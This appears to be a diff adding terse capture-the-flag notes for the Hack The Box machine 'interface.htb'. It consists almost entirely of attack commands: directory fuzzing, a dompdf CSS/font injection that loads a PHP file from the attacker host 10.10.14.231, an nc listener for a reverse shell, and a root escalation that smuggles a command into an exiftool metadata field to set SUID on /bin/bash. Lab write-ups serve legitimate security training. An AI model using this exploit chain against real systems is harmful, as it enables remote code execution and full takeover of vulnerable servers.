@@ -1,0 +1,30 @@
+$ nmap -sC -sV 10.10.11.200
+--> interface.htb
+request: --> prd.m.rendering-api.interface.htb
+
+- /vendor/dompdf
+- /api/html2pdf
+
+$ ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-small-directories.txt -X POST -d ‘{“FUZZ”:”FUZZ”}’ -u http://prd.m.rendering-api.interface.htb/api/html2pdf
+parameter: html
+
+
+POST /api/html2pdf
+Host: prd.m.rendering-api.interface.htb
+{
+"html": "<link rel=stylesheet href='http://10.10.14.231/exploit.css'>"
+}
+
+$ echo -n 'http://10.10.14.231/exploit_font.php' |md5sum
+filename: exploitfont_normal_0d850d48e8b81a85474728ba8f99d6dd.php
+
+$ nc -lvnp 4554
+
+GET /vendor/dompdf/dompdf/lib/fonts/exploitfont_normal_0d850d48e8b81a85474728ba8f99d6dd.php
+
+--> /usr/local/sbin/cleancache.sh
+$ echo -e '#!/bin/bash\nchmod u+s /bin/bash' > privesc.sh
+$ chmod +x privesc.sh
+$ touch privesc
+$ exiftool -Producer='a[$(/tmp/privesc.sh>&2)]+42' privesc
+$ bash -p
